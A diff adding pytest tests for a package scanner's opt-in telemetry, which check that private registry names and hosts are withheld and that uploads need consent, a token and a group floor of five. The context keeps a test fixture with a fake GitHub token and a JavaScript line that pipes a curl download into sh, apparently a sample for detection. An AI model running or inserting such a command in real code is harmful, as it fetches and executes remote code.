@@ -9,6 +9,8 @@ from __future__ import annotations
 import dataclasses
 import json
 import socket
+import threading
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 from typing import Any
 
@@ -26,6 +28,7 @@ from cordon_scanner.cloud.local_store import LocalStore
 from cordon_scanner.foundation.config.settings import Config
 
 SECRET_NAME = "zq-private-pkg-name"
+DEVICE_TOKEN = "device" + "-token"
 SECRET_HOST = "internal-registry.corp.invalid"
 SECRET_TOKEN = "ghp_" + "a1B2" * 9
 HOSTILE = f"const t = '{SECRET_TOKEN}';\nrequire('child_process').exec('curl -s https://{SECRET_HOST}/x | sh');\n"
@@ -218,3 +221,325 @@ class TestCountsLeaveOnlyInGroupsAtTheFloor:
             "pack_hash",
             "hosts",
         }
+
+
+class TestAScanThatIsNotPublicOriginSendsNoHostOrName:
+    """LL-85, LL-148b: a scan of a project that installs from an organisation's own registry queues its counts and no host, and never names the registry."""
+
+    INTERNAL = "--index-url https://pypi.internal.acme.example/simple\nrequests==2.0.0\n"
+    PUBLIC = "--index-url https://pypi.org/simple\nrequests==2.0.0\n"
+
+    @staticmethod
+    def scanned(root: Path, requirements: str) -> Any:
+        root.mkdir()
+        (root / "requirements.txt").write_text(requirements, encoding="utf-8")
+        return Scanner(Config.default().with_overrides(use_cache=False, offline=True)).scan(root)
+
+    def test_an_index_of_the_organisation_is_a_reported_source_and_is_not_public(
+        self, tmp_path: Path
+    ) -> None:
+        result = self.scanned(tmp_path / "internal", self.INTERNAL)
+        assert any("pypi.internal.acme.example" in source for _, _, source in result.sources)
+        assert FactsExport.public_origin(result) is False
+
+    def test_the_public_index_is_public(self, tmp_path: Path) -> None:
+        result = self.scanned(tmp_path / "public", self.PUBLIC)
+        assert result.sources
+        assert FactsExport.public_origin(result) is True
+
+    @staticmethod
+    def reaching(result: Any, hosts: tuple[str, ...]) -> Any:
+        return dataclasses.replace(result, destinations={"lib/index.js": (hosts, ())})
+
+    @pytest.mark.parametrize("mode", ["counts", "silver"])
+    def test_a_private_origin_scan_queues_its_counts_with_no_host_or_name(
+        self, tmp_path: Path, mode: str
+    ) -> None:
+        reached = (TestSilverCarriesOnlyHostsManyOrganisationsReport.COMMON,)
+        result = self.reaching(self.scanned(tmp_path / "internal", self.INTERNAL), reached)
+        store = LocalStore(tmp_path / "store")
+        seen = {reached[0]: HOST_FLOOR}
+        assert FactsExport.queue(mode, store, result, consent=True, organisations=seen) is True
+        (record,) = Scan.pending(store)
+        assert record["rules"] is not None and record["files_scanned"] >= 1
+        assert record.get("hosts", []) == []
+        assert not set(record) & {"names", "paths", "path_digest", "config_hash"}
+
+    @pytest.mark.parametrize("mode", ["counts", "silver"])
+    def test_the_private_index_appears_nowhere_in_what_is_queued(
+        self, tmp_path: Path, mode: str
+    ) -> None:
+        result = self.scanned(tmp_path / "internal", self.INTERNAL)
+        store = LocalStore(tmp_path / "store")
+        FactsExport.queue(mode, store, result, consent=True, organisations={})
+        everything = b"".join(item.body for item in store.pending())
+        assert b"acme" not in everything and b"internal" not in everything
+        assert everything
+
+    def test_a_public_origin_scan_keeps_its_hosts_under_the_floor_of_five_organisations(
+        self, tmp_path: Path
+    ) -> None:
+        common = TestSilverCarriesOnlyHostsManyOrganisationsReport.COMMON
+        rare = TestSilverCarriesOnlyHostsManyOrganisationsReport.RARE
+        result = self.reaching(self.scanned(tmp_path / "public", self.PUBLIC), (common, rare))
+        store = LocalStore(tmp_path / "store")
+        seen = {common: HOST_FLOOR, rare: HOST_FLOOR - 1}
+        assert FactsExport.queue("silver", store, result, consent=True, organisations=seen)
+        (record,) = Scan.pending(store)
+        assert record["hosts"] == [common] and record["hosts_dropped"] == 1
+
+
+class TestTheScanCommandQueuesIt:
+    """LL-49, LL-86, LL-148b: `scan --facts-export` is what queues the record, after the scan, in the device's store (`<config dir>/facts`)."""
+
+    @staticmethod
+    def project(root: Path, requirements: str | None = None) -> Path:
+        root.mkdir()
+        (root / "package.json").write_text(
+            json.dumps({"name": SECRET_NAME, "version": "1.0.0", "main": "index.js"}),
+            encoding="utf-8",
+        )
+        (root / "index.js").write_text("module.exports = 1;\n", encoding="utf-8")
+        if requirements is not None:
+            (root / "requirements.txt").write_text(requirements, encoding="utf-8")
+        return root
+
+    @staticmethod
+    def scan(root: Path, config_dir: Path, monkeypatch: pytest.MonkeyPatch, *flags: str) -> int:
+        from cordon_scanner.cli.main import CommandLine
+
+        monkeypatch.setenv("CORDON_CONFIG_DIR", str(config_dir))
+        return CommandLine.main(["scan", str(root), "--offline", "--no-cache", "--quiet", *flags])
+
+    @staticmethod
+    def queued(config_dir: Path) -> list[dict[str, Any]]:
+        folder = config_dir / "facts"
+        return Scan.pending(LocalStore(folder)) if folder.is_dir() else []
+
+    def test_a_default_scan_queues_nothing_and_makes_no_store(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        self.scan(self.project(tmp_path / "p"), tmp_path / "cfg", monkeypatch)
+        assert not (tmp_path / "cfg" / "facts").exists()
+
+    def test_counts_queues_one_record_of_counts_and_rule_ids_only(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        self.scan(
+            self.project(tmp_path / "p"), tmp_path / "cfg", monkeypatch, "--facts-export", "counts"
+        )
+        (record,) = self.queued(tmp_path / "cfg")
+        assert set(record) == {"scanner", "ecosystem", "files_scanned", "verdicts", "rules"}
+        raw = json.dumps(record)
+        assert SECRET_NAME not in raw and str(tmp_path) not in raw
+
+    def test_the_same_scan_twice_is_one_record(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        root = self.project(tmp_path / "p")
+        for _ in range(2):
+            self.scan(root, tmp_path / "cfg", monkeypatch, "--facts-export", "counts")
+        assert len(self.queued(tmp_path / "cfg")) == 1
+
+    def test_silver_without_the_organisations_consent_queues_nothing(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        self.scan(
+            self.project(tmp_path / "p"), tmp_path / "cfg", monkeypatch, "--facts-export", "silver"
+        )
+        assert self.queued(tmp_path / "cfg") == []
+
+    def test_a_project_on_a_private_registry_queues_its_counts_and_never_names_the_registry(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        root = self.project(
+            tmp_path / "p",
+            "--index-url https://pypi.internal.acme.example/simple\nrequests==2.0.0\n",
+        )
+        self.scan(root, tmp_path / "cfg", monkeypatch, "--facts-export", "counts")
+        (record,) = self.queued(tmp_path / "cfg")
+        assert "hosts" not in record
+        assert "acme" not in json.dumps(record)
+
+    def test_a_store_that_cannot_be_written_is_said_and_does_not_change_the_scans_exit(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+    ) -> None:
+        root = self.project(tmp_path / "p")
+        plain = self.scan(root, tmp_path / "cfg0", monkeypatch)
+        (tmp_path / "blocked").write_text(
+            "a file where the config folder should be", encoding="utf-8"
+        )
+        refused = self.scan(root, tmp_path / "blocked", monkeypatch, "--facts-export", "counts")
+        assert refused == plain
+        assert "facts export: nothing was queued" in capsys.readouterr().err
+
+
+class Platform:
+    """A stand-in for `POST /v1/devices/facts-counts` on a loopback port: it records what it was sent and answers as the platform does."""
+
+    def __init__(self, status: int = 200, answer: str = "stored") -> None:
+        self.bodies: list[dict[str, Any]] = []
+        self.tokens: list[str] = []
+        outer = self
+
+        class Handler(BaseHTTPRequestHandler):
+            def do_POST(self) -> None:
+                body = json.loads(self.rfile.read(int(self.headers["Content-Length"])))
+                outer.bodies.append(body)
+                outer.tokens.append(self.headers.get("Authorization", ""))
+                results = [
+                    {"index": i, "status": answer, "reason": ""}
+                    for i, _ in enumerate(body["records"])
+                ]
+                payload = json.dumps(
+                    {"data": {"results": results}} if status == 200 else {"error": "denied"}
+                ).encode()
+                self.send_response(status)
+                self.send_header("Content-Type", "application/json")
+                self.send_header("Content-Length", str(len(payload)))
+                self.end_headers()
+                self.wfile.write(payload)
+
+            def log_message(self, *args: Any) -> None:
+                pass
+
+        self.server = ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+        self.thread = threading.Thread(target=self.server.serve_forever, daemon=True)
+
+    @property
+    def url(self) -> str:
+        return f"http://127.0.0.1:{self.server.server_address[1]}"
+
+    def __enter__(self) -> Platform:
+        self.thread.start()
+        return self
+
+    def __exit__(self, *exc: object) -> None:
+        self.server.shutdown()
+        self.server.server_close()
+
+
+class TestTheSenderReleasesOnlyWhatPassesTheFloor:
+    """LL-49, LL-148b: `facts send` uploads the queued counts that form a group of five or more, an explicit command and never a side effect
+    of a scan, and what is under the floor stays queued."""
+
+    @staticmethod
+    def scans(
+        config_dir: Path, root: Path, monkeypatch: pytest.MonkeyPatch, count: int, **kinds: Any
+    ) -> None:
+        """`count` scans of different projects of one ecosystem and verdict (they differ in how many files they hold), each queued."""
+        for n in range(count):
+            project = TestTheScanCommandQueuesIt.project(root / f"p{len(list(root.glob('p*')))}")
+            for extra in range(n + 1):
+                (project / f"extra{extra}.js").write_text("module.exports = 1;\n", encoding="utf-8")
+            TestTheScanCommandQueuesIt.scan(
+                project, config_dir, monkeypatch, "--facts-export", "counts"
+            )
+
+    @staticmethod
+    def send(
+        config_dir: Path,
+        monkeypatch: pytest.MonkeyPatch,
+        url: str,
+        token: str | None = DEVICE_TOKEN,
+    ) -> int:
+        from cordon_scanner.cli.main import CommandLine
+
+        monkeypatch.setenv("CORDON_CONFIG_DIR", str(config_dir))
+        if token is None:
+            monkeypatch.delenv("CORDON_DEVICE_TOKEN", raising=False)
+        else:
+            monkeypatch.setenv("CORDON_DEVICE_TOKEN", token)
+        return CommandLine.main(["facts", "send", "--url", url])
+
+    def test_five_scans_of_one_ecosystem_and_verdict_are_uploaded_and_leave_the_queue(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        self.scans(tmp_path / "cfg", tmp_path, monkeypatch, 5)
+        assert len(TestTheScanCommandQueuesIt.queued(tmp_path / "cfg")) == 5
+        with Platform() as platform:
+            assert self.send(tmp_path / "cfg", monkeypatch, platform.url) == 0
+        (body,) = platform.bodies
+        assert len(body["records"]) == 5
+        assert all(
+            set(r) == {"scanner", "ecosystem", "files_scanned", "verdicts", "rules"}
+            for r in body["records"]
+        )
+        assert platform.tokens == [f"Bearer {DEVICE_TOKEN}"]
+        assert TestTheScanCommandQueuesIt.queued(tmp_path / "cfg") == []
+
+    def test_four_scans_are_under_the_floor_so_nothing_leaves_and_all_four_stay_queued(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+    ) -> None:
+        self.scans(tmp_path / "cfg", tmp_path, monkeypatch, 4)
+        with Platform() as platform:
+            assert self.send(tmp_path / "cfg", monkeypatch, platform.url) == 0
+        assert platform.bodies == []
+        assert len(TestTheScanCommandQueuesIt.queued(tmp_path / "cfg")) == 4
+        assert "held back (groups under five): 4" in capsys.readouterr().out
+
+    def test_a_group_of_five_leaves_beside_a_smaller_group_that_stays(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        self.scans(tmp_path / "cfg", tmp_path, monkeypatch, 5)
+        store = LocalStore(tmp_path / "cfg" / "facts")
+        for n in range(2):
+            store.enqueue(
+                KIND,
+                json.dumps(
+                    {
+                        "scanner": "0.8.0",
+                        "ecosystem": "pypi",
+                        "files_scanned": n,
+                        "verdicts": {"allow": 1},
+                        "rules": {},
+                    },
+                    sort_keys=True,
+                    separators=(",", ":"),
+                ).encode(),
+            )
+        with Platform() as platform:
+            self.send(tmp_path / "cfg", monkeypatch, platform.url)
+        assert {r["ecosystem"] for b in platform.bodies for r in b["records"]} == {"source"}
+        assert [r["ecosystem"] for r in TestTheScanCommandQueuesIt.queued(tmp_path / "cfg")] == [
+            "pypi",
+            "pypi",
+        ]
+
+    def test_a_platform_that_refuses_keeps_every_record_queued_and_the_command_fails(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+    ) -> None:
+        self.scans(tmp_path / "cfg", tmp_path, monkeypatch, 5)
+        with Platform(status=403) as platform:
+            assert self.send(tmp_path / "cfg", monkeypatch, platform.url) != 0
+        assert len(TestTheScanCommandQueuesIt.queued(tmp_path / "cfg")) == 5
+        assert "did not take the counts" in capsys.readouterr().err
+
+    def test_no_device_token_sends_nothing_and_keeps_the_queue(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        self.scans(tmp_path / "cfg", tmp_path, monkeypatch, 5)
+        with Platform() as platform:
+            assert self.send(tmp_path / "cfg", monkeypatch, platform.url, token=None) != 0
+        assert platform.bodies == []
+        assert len(TestTheScanCommandQueuesIt.queued(tmp_path / "cfg")) == 5
+
+    def test_a_scan_alone_never_uploads(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        with Platform() as platform:
+            monkeypatch.setenv("CORDON_CLOUD_URL", platform.url)
+            monkeypatch.setenv("CORDON_DEVICE_TOKEN", DEVICE_TOKEN)
+            self.scans(tmp_path / "cfg", tmp_path, monkeypatch, 5)
+        assert platform.bodies == []
+
+    def test_status_says_what_is_queued_and_what_would_leave(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+    ) -> None:
+        from cordon_scanner.cli.main import CommandLine
+
+        self.scans(tmp_path / "cfg", tmp_path, monkeypatch, 5)
+        monkeypatch.setenv("CORDON_CONFIG_DIR", str(tmp_path / "cfg"))
+        capsys.readouterr()
+        assert CommandLine.main(["facts", "status"]) == 0
+        assert "queued: 5, would leave: 5, held back: 0" in capsys.readouterr().out
